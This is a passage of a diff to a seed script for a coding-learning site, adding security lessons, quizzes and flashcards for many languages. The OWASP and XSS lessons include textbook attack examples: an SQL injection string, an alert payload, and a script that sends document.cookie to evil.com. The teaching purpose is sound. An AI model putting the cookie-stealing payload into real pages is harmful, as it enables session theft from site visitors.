+- Legal penalties (GDPR fines, etc.)
+
+## The CIA Triad
+
+The three pillars of information security:
+
+1. **Confidentiality** — Only authorized people can access data
+2. **Integrity** — Data cannot be tampered with
+3. **Availability** — Systems are accessible when needed
+
+## Common Threat Categories
+
+| Threat | Description |
+|--------|-------------|
+| **Phishing** | Tricking users into revealing credentials |
+| **Malware** | Malicious software (viruses, ransomware) |
+| **Injection** | Inserting malicious code into applications |
+| **XSS** | Running scripts in other users' browsers |
+| **DDoS** | Overwhelming servers with traffic |
+| **MITM** | Intercepting communications |`, [
+    { type: "quiz", prompt: "What does CIA stand for in cybersecurity?", options: ["Central Intelligence Agency", "Confidentiality, Integrity, Availability", "Code, Infrastructure, Access", "Computer Information Architecture"], answer: "Confidentiality, Integrity, Availability" },
+    { type: "quiz", prompt: "What is phishing?", options: ["A type of malware", "Tricking users into revealing credentials", "A denial of service attack", "Intercepting data"], answer: "Tricking users into revealing credentials" },
+    { type: "fill-blank", prompt: "The three pillars are Confidentiality, ____, and Availability", answer: "Integrity" },
+  ]);
+
+  await lesson(secM1.id, "OWASP Top 10", 2, `# OWASP Top 10
+
+The OWASP Top 10 is the most important web security awareness document. It represents the most critical security risks.
+
+## 1. Broken Access Control
+Users can act outside their intended permissions.
+\`\`\`
+❌ GET /api/users/123/profile  (anyone can access any user's profile)
+✅ Check that the requesting user owns the resource
+\`\`\`
+
+## 2. Cryptographic Failures
+Sensitive data exposed due to weak/missing encryption.
+- Store passwords with bcrypt, NOT plain text
+- Use HTTPS everywhere
+- Don't expose API keys in frontend code
+
+## 3. Injection (SQL, XSS, Command)
+
+**SQL Injection**:
+\`\`\`sql
+-- User types: ' OR 1=1 --
+SELECT * FROM users WHERE name = '' OR 1=1 --'
+-- Returns ALL users!
+\`\`\`
+
+**Prevention**: Always use parameterized queries:
+\`\`\`javascript
+// ❌ NEVER concatenate user input
+db.query("SELECT * FROM users WHERE id = " + userId);
+
+// ✅ Use parameterized queries
+db.query("SELECT * FROM users WHERE id = $1", [userId]);
+\`\`\`
+
+## 4. Cross-Site Scripting (XSS)
+
+Attacker injects scripts into web pages viewed by other users:
+\`\`\`html
+<!-- Attacker posts this as a comment -->
+<script>document.location='https://evil.com/?c='+document.cookie</script>
+\`\`\`
+
+**Prevention**: Always escape/sanitize user output.
+
+## 5. Security Misconfiguration
+- Default credentials left unchanged
+- Unnecessary features enabled
+- Missing security headers
+- Verbose error messages revealing system info`, [
+    { type: "quiz", prompt: "What is SQL Injection?", options: ["Adding SQL to a database", "Inserting malicious SQL through user input", "A database backup method", "A SQL optimization technique"], answer: "Inserting malicious SQL through user input" },
+    { type: "quiz", prompt: "How do you prevent SQL injection?", options: ["String concatenation", "Parameterized queries", "Longer passwords", "HTTPS"], answer: "Parameterized queries" },
+    { type: "fill-blank", prompt: "Always store passwords with ____, never as plain text", answer: "bcrypt" },
+  ]);
+
+  await lesson(secM1.id, "Authentication & Passwords", 3, `# Authentication Security
+
+## Password Storage
+
+**NEVER store plain text passwords!**
+
+\`\`\`javascript
+// ❌ TERRIBLE
+const password = "mypassword123";
+db.save({ password: password });
+
+// ✅ CORRECT: Hash with bcrypt
+const bcrypt = require('bcryptjs');
+const hash = await bcrypt.hash(password, 12);
+db.save({ password: hash });
+
+// Verify
+const isValid = await bcrypt.compare(userInput, hash);
+\`\`\`
+
+## JWT (JSON Web Tokens)
+
+JWTs are used for stateless authentication:
+
+1. User logs in → server creates a JWT
+2. JWT is sent with every request
+3. Server verifies the JWT signature
+
+\`\`\`
+Header.Payload.Signature
+eyJhbGciOiJIUzI1NiJ9.eyJ1c2VyIjoiYWxpY2UifQ.signature
+\`\`\`
+
+## Best Practices
+
+- ✅ Enforce strong passwords (minimum 8 chars, mixed case)
+- ✅ Implement rate limiting on login
+- ✅ Use multi-factor authentication (MFA)
+- ✅ Set token expiration (don't use forever-tokens)
+- ✅ Use HTTPS everywhere
+- ❌ Don't store tokens in localStorage for sensitive apps
+- ❌ Don't send passwords in URLs`, [
+    { type: "quiz", prompt: "How should passwords be stored?", options: ["Plain text", "Encrypted", "Hashed with bcrypt", "Base64 encoded"], answer: "Hashed with bcrypt" },
+    { type: "fill-blank", prompt: "JWT stands for JSON Web ____", answer: "Token" },
+    { type: "quiz", prompt: "What is rate limiting used for?", options: ["Speeding up requests", "Preventing brute force attacks", "Caching data", "Encrypting passwords"], answer: "Preventing brute force attacks" },
+  ]);
+
+  const secM2 = await prisma.module.create({
+    data: { languageId: security.id, title: "Attack & Defense", description: "Common attack patterns and how to defend against them", order: 2 },
+  });
+
+  await lesson(secM2.id, "Cross-Site Scripting (XSS) Deep Dive", 4, `# Cross-Site Scripting (XSS)
+
+XSS is one of the most common web vulnerabilities. It allows attackers to run JavaScript in other users' browsers.
+
+## Types of XSS
+
+### 1. Stored XSS (Persistent)
+Malicious script is stored in the database and shown to all users.
+- Example: A comment field that doesn't sanitize input
+- The script runs every time someone views the page
+
+### 2. Reflected XSS
+Malicious script is embedded in a URL and reflected back.
+\`\`\`
+https://example.com/search?q=<script>alert('XSS')</script>
+\`\`\`
+
+### 3. DOM-Based XSS
+The attack happens entirely in the browser via JavaScript manipulation.
+
+## Prevention
+
+\`\`\`javascript
+// ❌ Dangerous: directly inserting user input
+element.innerHTML = userInput;
+
+// ✅ Safe: use textContent (no HTML parsing)
+element.textContent = userInput;
+
+// ✅ In React: JSX auto-escapes by default
+<p>{userInput}</p>  // Safe!
+
+// ❌ But dangerouslySetInnerHTML is dangerous:
+<div dangerouslySetInnerHTML={{__html: userInput}} />  // ❌
+\`\`\`
+
+## Content Security Policy (CSP)
+
+Use CSP headers to restrict where scripts can load from:
+\`\`\`
+Content-Security-Policy: script-src 'self'; object-src 'none'
+\`\`\``, [
+    { type: "quiz", prompt: "Which XSS type stores the malicious script in the database?", options: ["Reflected", "Stored", "DOM-based", "Blind"], answer: "Stored" },
+    { type: "fill-blank", prompt: "In JavaScript, use element.____ to safely set text content", answer: "textContent" },
+    { type: "quiz", prompt: "Does React's JSX auto-escape user input by default?", options: ["No", "Yes", "Only for numbers", "Only with a plugin"], answer: "Yes" },
+  ]);
+
+  await lesson(secM2.id, "Network Security Basics", 5, `# Network Security
+
+## HTTPS
+
+HTTPS encrypts data between browser and server using TLS.
+
+Without HTTPS:
+\`\`\`
+Browser → [password: "abc123"] → Server
+        ↑ Anyone on the network can read this!
+\`\`\`
+
+With HTTPS:
+\`\`\`
+Browser → [encrypted gibberish] → Server
+        ↑ Even if intercepted, it's unreadable
+\`\`\`
+
+## CORS (Cross-Origin Resource Sharing)
+
+CORS controls which websites can make requests to your API.
+
+\`\`\`javascript
+// Only allow your frontend
+app.use(cors({
+  origin: "https://yoursite.com",
+  methods: ["GET", "POST"],
+  credentials: true,
+}));
+\`\`\`
+
+## Security Headers
+
+\`\`\`javascript
+// Using helmet.js (Express middleware)
+const helmet = require('helmet');
+app.use(helmet());
+
+// This sets many headers including:
+// X-Content-Type-Options: nosniff
+// X-Frame-Options: DENY
+// Strict-Transport-Security: max-age=...
+\`\`\`
+
+## Rate Limiting
+
+Prevent brute force and DDoS attacks:
+
+\`\`\`javascript
+const rateLimit = require('express-rate-limit');
+
+const limiter = rateLimit({
+  windowMs: 15 * 60 * 1000, // 15 minutes
+  max: 100, // max 100 requests per window
+});
+
+app.use(limiter);
+\`\`\``, [
+    { type: "quiz", prompt: "What does HTTPS protect against?", options: ["SQL injection", "XSS attacks", "Eavesdropping on network traffic", "Weak passwords"], answer: "Eavesdropping on network traffic" },
+    { type: "fill-blank", prompt: "CORS stands for Cross-Origin Resource ____", answer: "Sharing" },
+    { type: "quiz", prompt: "What does helmet.js do in Express?", options: ["Rate limiting", "Sets security headers", "Encrypts database", "Manages authentication"], answer: "Sets security headers" },
+  ]);
+
+  console.log("  ✓ Security lessons seeded");
+
+  /* ═════════════════════════════════════════════════════════════════════════
      9. ACHIEVEMENTS
      ═════════════════════════════════════════════════════════════════════════ */
   const achievementData = [
@@ -3631,6 +4890,13 @@ delete[] arr;  // Free array memory
     java: java.id,
     csharp: csharp.id,
     cpp: cpp.id,
+    ruby: ruby.id,
+    sql: sql.id,
+    typescript: typescript.id,
+    go: golang.id,
+    rust: rust.id,
+    ai: ai.id,
+    security: security.id,
   };
 
   for (const [slug, langId] of Object.entries(langMap)) {
@@ -3689,6 +4955,119 @@ delete[] arr;  // Free array memory
   }
 
   console.log("  ✓ Daily challenges seeded");
+
+  /* ═════════════════════════════════════════════════════════════════════════
+     12. PREMADE FLASHCARDS (system flashcards for all languages)
+     ═════════════════════════════════════════════════════════════════════════ */
+  const premadeFlashcards = [
+    // HTML
+    { languageId: html.id, front: "What does HTML stand for?", back: "HyperText Markup Language" },
+    { languageId: html.id, front: "What tag creates a hyperlink?", back: "<a href=\"url\">link text</a>" },
+    { languageId: html.id, front: "What is the correct HTML for an image?", back: "<img src=\"image.jpg\" alt=\"description\">" },
+    { languageId: html.id, front: "What tag creates a numbered list?", back: "<ol> (ordered list)" },
+    { languageId: html.id, front: "What is the purpose of the <head> tag?", back: "Contains metadata, title, links to stylesheets, and scripts — not visible content" },
+    { languageId: html.id, front: "What is semantic HTML?", back: "Using meaningful tags (header, nav, main, article, footer) instead of generic div/span" },
+
+    // CSS
+    { languageId: css.id, front: "What does CSS stand for?", back: "Cascading Style Sheets" },
+    { languageId: css.id, front: "How do you center a div horizontally with flexbox?", back: "display: flex; justify-content: center;" },
+    { languageId: css.id, front: "What is the CSS box model?", back: "Content → Padding → Border → Margin (from inside out)" },
+    { languageId: css.id, front: "Difference between margin and padding?", back: "Margin is space outside the border; padding is space inside the border" },
+    { languageId: css.id, front: "What does 'position: absolute' do?", back: "Positions element relative to its nearest positioned ancestor, removed from normal flow" },
+    { languageId: css.id, front: "What is a media query?", back: "@media (max-width: 768px) { } — applies styles based on screen size" },
+
+    // JavaScript
+    { languageId: javascript.id, front: "What is the difference between let and const?", back: "let can be reassigned, const cannot be reassigned after declaration" },
+    { languageId: javascript.id, front: "What is a closure?", back: "A function that remembers variables from its outer scope even after the outer function returns" },
+    { languageId: javascript.id, front: "What does === do vs ==?", back: "=== checks value AND type (strict), == checks value only with type coercion" },
+    { languageId: javascript.id, front: "What is an arrow function?", back: "const fn = (a, b) => a + b; — shorter syntax that also doesn't bind its own 'this'" },
+    { languageId: javascript.id, front: "What is a Promise?", back: "An object representing the eventual completion (or failure) of an async operation" },
+    { languageId: javascript.id, front: "What does Array.map() do?", back: "Creates a new array by transforming each element: [1,2,3].map(x => x*2) → [2,4,6]" },
+    { languageId: javascript.id, front: "What is the DOM?", back: "Document Object Model — the browser's tree-like representation of the HTML page" },
+    { languageId: javascript.id, front: "What is event bubbling?", back: "Events propagate from the target element up through parent elements in the DOM tree" },
+
+    // Python
+    { languageId: python.id, front: "How do you create a list in Python?", back: "my_list = [1, 2, 3] — square brackets" },
+    { languageId: python.id, front: "What is a dictionary in Python?", back: "A collection of key-value pairs: {'name': 'Alice', 'age': 25}" },
+    { languageId: python.id, front: "What does len() do?", back: "Returns the length of a sequence: len([1,2,3]) → 3, len('hello') → 5" },
+    { languageId: python.id, front: "What is a list comprehension?", back: "[x**2 for x in range(5)] → [0, 1, 4, 9, 16] — concise way to create lists" },
+    { languageId: python.id, front: "Difference between a tuple and a list?", back: "Tuples are immutable (can't change after creation), lists are mutable" },
+    { languageId: python.id, front: "What does 'self' refer to in a class?", back: "The current instance of the class — like 'this' in other languages" },
+    { languageId: python.id, front: "How do you handle exceptions in Python?", back: "try: ... except ExceptionType: ... finally: ..." },
+
+    // Java
+    { languageId: java.id, front: "What is the main method signature in Java?", back: "public static void main(String[] args)" },
+    { languageId: java.id, front: "Difference between == and .equals() in Java?", back: "== compares references (memory addresses), .equals() compares values" },
+    { languageId: java.id, front: "What is a class vs an object?", back: "A class is a blueprint/template; an object is an instance of a class" },
+    { languageId: java.id, front: "What are the four OOP pillars?", back: "Encapsulation, Inheritance, Polymorphism, Abstraction" },
+    { languageId: java.id, front: "What is the difference between int and Integer?", back: "int is a primitive type, Integer is a wrapper class (object)" },
+
+    // C#
+    { languageId: csharp.id, front: "What is the C# entry point?", back: "static void Main(string[] args) { } — or top-level statements in C# 9+" },
+    { languageId: csharp.id, front: "What is LINQ in C#?", back: "Language Integrated Query — query collections like databases: list.Where(x => x > 5)" },
+    { languageId: csharp.id, front: "What is a namespace in C#?", back: "A container for organizing classes and avoiding name conflicts" },
+    { languageId: csharp.id, front: "Difference between struct and class in C#?", back: "Structs are value types (stack), classes are reference types (heap)" },
+
+    // C++
+    { languageId: cpp.id, front: "What is a pointer in C++?", back: "A variable that stores a memory address: int* ptr = &x;" },
+    { languageId: cpp.id, front: "What is the difference between new and malloc?", back: "new calls constructor and returns typed pointer; malloc just allocates raw memory" },
+    { languageId: cpp.id, front: "What does RAII stand for?", back: "Resource Acquisition Is Initialization — tie resource lifetime to object scope" },
+    { languageId: cpp.id, front: "What is a reference in C++?", back: "An alias for an existing variable: int& ref = x; — must be initialized, cannot be null" },
+
+    // Ruby
+    { languageId: ruby.id, front: "What is puts vs print in Ruby?", back: "puts adds a newline after output, print does not" },
+    { languageId: ruby.id, front: "How do you define a method in Ruby?", back: "def method_name(params) ... end" },
+    { languageId: ruby.id, front: "What does .each do in Ruby?", back: "Iterates over each element: [1,2,3].each { |n| puts n }" },
+    { languageId: ruby.id, front: "What is a symbol in Ruby?", back: "An immutable identifier like :name — used as hash keys for better performance" },
+
+    // SQL
+    { languageId: sql.id, front: "What is a PRIMARY KEY?", back: "A column that uniquely identifies each row in a table — cannot be null or duplicate" },
+    { languageId: sql.id, front: "What is the difference between WHERE and HAVING?", back: "WHERE filters rows before grouping, HAVING filters groups after GROUP BY" },
+    { languageId: sql.id, front: "What is a FOREIGN KEY?", back: "A column that references the primary key of another table — creates a relationship" },
+    { languageId: sql.id, front: "What is the difference between INNER JOIN and LEFT JOIN?", back: "INNER JOIN returns only matching rows; LEFT JOIN returns all left table rows plus matches" },
+
+    // TypeScript
+    { languageId: typescript.id, front: "What is the 'any' type?", back: "A type that accepts any value — disables type checking (avoid when possible)" },
+    { languageId: typescript.id, front: "What is an interface in TypeScript?", back: "A contract defining the shape of an object: interface User { name: string; age: number; }" },
+    { languageId: typescript.id, front: "What is a union type?", back: "A type that can be one of several types: string | number" },
+    { languageId: typescript.id, front: "What does 'readonly' do?", back: "Prevents a property from being modified after initialization" },
+
+    // Go
+    { languageId: golang.id, front: "What is a goroutine?", back: "A lightweight thread managed by the Go runtime — started with 'go functionName()'" },
+    { languageId: golang.id, front: "What is the := operator in Go?", back: "Short variable declaration — declares and assigns: name := \"Alice\"" },
+    { languageId: golang.id, front: "Does Go have classes?", back: "No — Go uses structs with methods instead of classes" },
+    { languageId: golang.id, front: "What is a channel in Go?", back: "A typed conduit for sending and receiving values between goroutines" },
+
+    // Rust
+    { languageId: rust.id, front: "What is ownership in Rust?", back: "Each value has exactly one owner; when the owner goes out of scope, the value is dropped" },
+    { languageId: rust.id, front: "What is borrowing in Rust?", back: "Referencing a value with & without taking ownership — allows reading without moving" },
+    { languageId: rust.id, front: "What does 'mut' mean in Rust?", back: "Marks a variable as mutable — variables are immutable by default" },
+    { languageId: rust.id, front: "What is the Option type in Rust?", back: "An enum that is either Some(value) or None — Rust's way of handling nullable values" },
+
+    // AI / ML
+    { languageId: ai.id, front: "What is the difference between supervised and unsupervised learning?", back: "Supervised uses labeled data (known outputs); unsupervised finds patterns in unlabeled data" },
+    { languageId: ai.id, front: "What is overfitting?", back: "When a model performs well on training data but poorly on new data — it memorized rather than learned" },
+    { languageId: ai.id, front: "What is a neural network?", back: "A computing system inspired by the brain, made of layers of interconnected nodes (neurons)" },
+    { languageId: ai.id, front: "What is gradient descent?", back: "An optimization algorithm that iteratively adjusts parameters to minimize a loss function" },
+    { languageId: ai.id, front: "What is a training/test split?", back: "Dividing data into training set (to learn) and test set (to evaluate) — commonly 80/20" },
+
+    // Security
+    { languageId: security.id, front: "What is SQL injection?", back: "An attack where malicious SQL is inserted through user input to manipulate the database" },
+    { languageId: security.id, front: "What is XSS?", back: "Cross-Site Scripting — injecting malicious scripts into web pages viewed by other users" },
+    { languageId: security.id, front: "What is HTTPS?", back: "HTTP Secure — encrypts data between browser and server using TLS/SSL" },
+    { languageId: security.id, front: "What is the CIA triad?", back: "Confidentiality, Integrity, Availability — the three pillars of information security" },
+    { languageId: security.id, front: "What is CORS?", back: "Cross-Origin Resource Sharing — controls which domains can make requests to your API" },
+  ];
+
+  await prisma.flashcard.createMany({
+    data: premadeFlashcards.map((f) => ({
+      ...f,
+      isPremade: true,
+      userId: null,
+    })),
+  });
+
+  console.log("  ✓ Premade flashcards seeded");
 
   console.log("✅ Seed completed successfully!");
 }
